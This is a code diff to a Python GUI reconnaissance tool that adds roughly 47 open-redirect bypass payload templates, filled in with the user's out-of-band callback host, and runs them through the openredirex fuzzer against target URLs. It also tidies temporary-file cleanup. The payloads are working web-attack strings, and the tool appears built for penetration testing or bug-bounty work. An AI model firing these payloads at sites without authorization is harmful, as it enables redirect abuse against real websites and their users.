@@ -6397,6 +6397,29 @@ class GhostReconGUI:
             return
         self._launch(self.run_openredirect, self.outputs["openredirect"], (urls,))
 
+    # openredirex's bundled payloads hard-code example.com / google.com as the
+    # redirect target. We substitute the user's Callback host so a fired redirect
+    # lands on their Collaborator/interactsh host instead of a dead placeholder.
+    _OREDIR_PAYLOAD_TMPL = [
+        "//{H}@google.com/%2f..", "///google.com/%2f..", "///{H}@google.com/%2f..",
+        "////google.com/%2f..", "https://google.com/%2f..", "https://{H}@google.com/%2f..",
+        "/https://google.com/%2f..", "/https://{H}@google.com/%2f..",
+        "//google.com/%2f%2e%2e", "//{H}@google.com/%2f%2e%2e", "///google.com/%2f%2e%2e",
+        "///{H}@google.com/%2f%2e%2e", "////google.com/%2f%2e%2e",
+        "/http://{H}", "/http:/{H}", "/https:/%5c{H}/", "/https://%09/{H}",
+        "/https://%5c{H}", "/https:///{H}/%2e%2e", "/https:///{H}/%2f%2e%2e",
+        "/https://{H}", "/https://{H}/", "/https://{H}/%2e%2e", "/https://{H}/%2e%2e%2f",
+        "/https://{H}/%2f%2e%2e", "/https://{H}/%2f..", "/https://{H}//", "/https:{H}",
+        "/%09/{H}", "/%2f%2f{H}", "/%5c{H}", "/.{H}", "//%09/{H}", "//%5c{H}",
+        "///%09/{H}", "///%5c{H}", "////%09/{H}", "////%5c{H}",
+        "/////{H}", "/////{H}/", "////\\;@{H}", "////{H}/",
+        "https://{H}", "//{H}", "http://{H}", "{H}", "//{H}/%2e%2e%2f",
+    ]
+
+    def _openredirect_payload_file(self, host):
+        payloads = [p.replace("{H}", host) for p in self._OREDIR_PAYLOAD_TMPL]
+        return self._tmp_list(payloads)
+
     def run_openredirect(self, urls):
         w = self.outputs["openredirect"]
         if not self.require(w, "openredirex"):
@@ -6406,18 +6429,32 @@ class GhostReconGUI:
         fuzzed = self._fuzzify_urls(urls)
         infile = self._tmp_list(fuzzed)
         out = os.path.join(outdir, "openredirect.txt")
+        host = self.gopts.get("oob_host", "").strip()
+        payfile = None
+        extra = ""
+        if host:
+            payfile = self._openredirect_payload_file(host)
+            extra = f"-p {shlex.quote(payfile)} "
+            self.append(w, f"[*] Using Callback host as redirect target: {host}\n")
+        else:
+            self.append(w, "[!] No Callback host set (Settings -> Global request "
+                           "settings) - using openredirex defaults (example.com/"
+                           "google.com). Set one to point redirects at your "
+                           "Collaborator/interactsh host.\n")
         # openredirex reads target URLs from stdin and swaps the FUZZ keyword.
-        cmd = (f"openredirex -k FUZZ -c {int(self.oredir_conc.get())} "
+        cmd = (f"openredirex -k FUZZ {extra}-c {int(self.oredir_conc.get())} "
                f"< {shlex.quote(infile)}")
         self.append(w, f"[*] {len(fuzzed)} fuzz-URL(s) from {len(urls)} input(s)\n")
         self.update_status("openredirex running ...")
         self.run_stream(cmd, w, shell=True, outfile=out)
         self.append(w, f"\n[+] Open redirect scan done -> {out}\n")
         self.update_status("Open redirect scan done.")
-        try:
-            os.unlink(infile)
-        except OSError:
-            pass
+        for f in (infile, payfile):
+            if f:
+                try:
+                    os.unlink(f)
+                except OSError:
+                    pass
 
     # ---- SSRF (custom callback-injection module) ---- #
     def _build_ssrf_subtab(self, nb):
